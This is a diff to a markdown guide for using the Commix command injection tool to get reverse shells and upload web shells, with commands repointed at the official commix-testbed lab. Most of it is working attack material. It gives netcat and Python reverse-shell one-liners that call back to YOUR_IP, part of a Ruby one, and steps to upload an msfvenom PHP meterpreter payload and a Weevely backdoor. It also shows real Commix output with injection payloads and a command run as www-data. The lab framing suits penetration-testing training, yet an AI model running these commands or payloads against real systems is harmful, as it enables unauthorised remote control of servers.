@@ -1,4 +1,30 @@
-This guide covers practical usage of **reverse shells** and **web shells** with Commix, a popular automated command injection exploitation tool. It includes multiple reverse shell techniques (Netcat-based and alternatives) and uploading/executing PHP-based web shells.
+This guide covers practical usage of **reverse shells** and **web shells** with Commix, a popular automated command injection exploitation tool. It includes multiple reverse shell techniques (Netcat-based and alternatives) and uploading/executing PHP-based web shells. Live PoC output in this guide was verified against the injection point at `http://localhost:8081/scenarios/regular/GET/classic.php?addr=127.0.0.1`, running the official [commix-testbed](https://github.com/commixproject/commix-testbed) Docker image.
+
+## Contents
+
+- [Reverse Shells](#reverse-shells)
+  - [1. Netcat (nc) Reverse Shell](#1-netcat-nc-reverse-shell)
+    - [Step 1: Prepare your local listener](#step-1-prepare-your-local-listener)
+    - [Step 2: Execute the netcat reverse shell on the target](#step-2-execute-the-netcat-reverse-shell-on-the-target)
+    - [Step 3: Using commix's built-in `reverse_tcp` shell module](#step-3-using-commixs-built-in-reverse_tcp-shell-module)
+    - [Step 4: Receive the reverse shell connection](#step-4-receive-the-reverse-shell-connection)
+  - [2. Reverse shells without netcat](#2-reverse-shells-without-netcat)
+    - [Step 1: Prepare your local listener](#step-1-prepare-your-local-listener-1)
+    - [Step 2: Execute one of the following reverse shell payloads via commix](#step-2-execute-one-of-the-following-reverse-shell-payloads-via-commix)
+    - [Step 3: Run commix with the chosen payload](#step-3-run-commix-with-the-chosen-payload)
+    - [Step 4: Catch the reverse shell connection](#step-4-catch-the-reverse-shell-connection)
+- [Web shells](#web-shells)
+  - [1. Upload and Execute a PHP Meterpreter Shell (Metasploit)](#1-upload-and-execute-a-php-meterpreter-shell-metasploit)
+    - [Step 1: Generate the PHP meterpreter payload](#step-1-generate-the-php-meterpreter-payload)
+    - [Step 2: Start Metasploit handler](#step-2-start-metasploit-handler)
+    - [Step 3: Upload and execute the payload using commix](#step-3-upload-and-execute-the-payload-using-commix)
+    - [Step 4: Get your meterpreter session](#step-4-get-your-meterpreter-session)
+  - [2. Upload and Use Weevely PHP Web Shell](#2-upload-and-use-weevely-php-web-shell)
+    - [Step 1: Generate Weevely backdoor shell](#step-1-generate-weevely-backdoor-shell)
+    - [Step 2: Upload weevely.php using commix](#step-2-upload-weevelyphp-using-commix)
+    - [Step 3: Connect to the web shell](#step-3-connect-to-the-web-shell)
+- [Notes and best practices](#notes-and-best-practices)
+
 
 ---
 
@@ -34,13 +60,13 @@ listening on [any] 1234 ...
 Run commix with the `--os-cmd` option to launch netcat on the target, connecting back to your machine:
 
 ```bash
-python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=127.0.0.1" --os-cmd="nc -e /bin/sh YOUR_IP 1234"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-cmd="nc -e /bin/sh YOUR_IP 1234"
 ```
 
 Alternatively, depending on the netcat binary present on the target:
 
 ```bash
-python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=127.0.0.1" --os-cmd="/bin/nc.traditional -e /bin/sh YOUR_IP 1234"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-cmd="/bin/nc.traditional -e /bin/sh YOUR_IP 1234"
 ```
 
 ---
@@ -50,7 +76,7 @@ python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=127.0.0.1" --os-cmd
 Commix offers an interactive shell option for reverse TCP shells:
 
 ```bash
-python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=127.0.0.1"
+python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1"
 ```
 
 Once inside the commix shell, the modes follow a `use` -> `set` -> `run` flow:
@@ -164,7 +190,9 @@ ruby -rsocket -e 'exit if fork;c=TCPSocket.new("YOUR_IP",1234);while(cmd=c.gets)
 Example for Python reverse shell:
 
 ```bash
-python commix.py --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" --os-cmd="python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("YOUR_IP",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'"
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
+  --os-cmd="python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("YOUR_IP",1234));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'"
 ```
 
 **PoC (verified against `http://localhost:8081`):** The GET `addr` parameter is the injection point.
@@ -173,10 +201,28 @@ actual callback needs a listener reachable from the target container, which this
 have) confirms the injection point itself is real:
 
 ```text
-[08:17:35] [info] GET parameter 'addr' appears to be injectable via results-based classic command injection technique.
-  * Payload: MUD;echo WYNGOW$((95+5))$(echo WYNGOW)WYNGOW;
-[08:17:35] [info] Executing operating system command: 'id'.
-execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+Identified the following injection point with a total of 63 HTTP(S) requests:
+Parameter: addr (GET)
+  * Technique: Results-based
+  * Type: Classic command injection
+  * Payload: DEV;echo ZOPOAQ$((74+97))$(echo ZOPOAQ)ZOPOAQ;
+
+  * Technique: Boolean-based
+  * Type: Blind command injection
+  * Payload: DEV;VUR="$(echo HCYNZS)";if [ ${#VUR} -eq 6 ];then echo QWHKWV;fi;
+
+  * Technique: Time-based
+  * Type: Blind command injection
+  * Payload: DEV;VUR=$(echo QDGNVH);VUR1=${#VUR};sleep $((5*(6==$VUR1)));
+
+  * Technique: File-based
+  * Type: Blind command injection
+  * Payload: DEV;echo ANNHDX >/var/www/commix-testbed.com/public_html/ANNHDX.txt;
+[23:16:43] [info] Fetching the target environment.
+Web application technology: 'Apache 2.4.7, PHP 5.5.9'
+Command shell: 'POSIX'
+[23:16:43] [info] Executing operating system command: 'id'.
+Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 ```
 
 The `www-data` in the "Expected output" block below matches this - the page runs as `www-data`, so a
@@ -247,7 +293,11 @@ exploit
 #### Step 3: Upload and execute the payload using commix
 
 ```bash
-python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=INJECT_HERE" --file-write="/root/Desktop/msfvenom.php" --file-dest="/var/www/msfvenom.php" --os-cmd="php -f /var/www/msfvenom.php"
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
+  --file-write="/root/Desktop/msfvenom.php" \
+  --file-dest="/var/www/msfvenom.php" \
+  --os-cmd="php -f /var/www/msfvenom.php"
 ```
 
 ---
@@ -286,7 +336,9 @@ Output:
 #### Step 2: Upload weevely.php using commix
 
 ```bash
-python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=INJECT_HERE" --file-write="/root/Desktop/weevely.php" --file-dest="/var/www/html/cmd/"
+python commix.py \
+  --url="http://commix-testbed/scenarios/regular/GET/classic.php?addr=127.0.0.1" \
+  --file-write="/root/Desktop/weevely.php" --file-dest="/var/www/html/cmd/"
 ```
 
 ---
@@ -296,7 +348,7 @@ python commix.py --url="http://TARGET_IP/cmd/normal.php?addr=INJECT_HERE" --file
 Access Weevely interface:
 
 ```bash
-weevely http://TARGET_IP/cmd/weevely.php commix
+weevely http://commix-testbed/cmd/weevely.php commix
 ```
 
 Example session output:
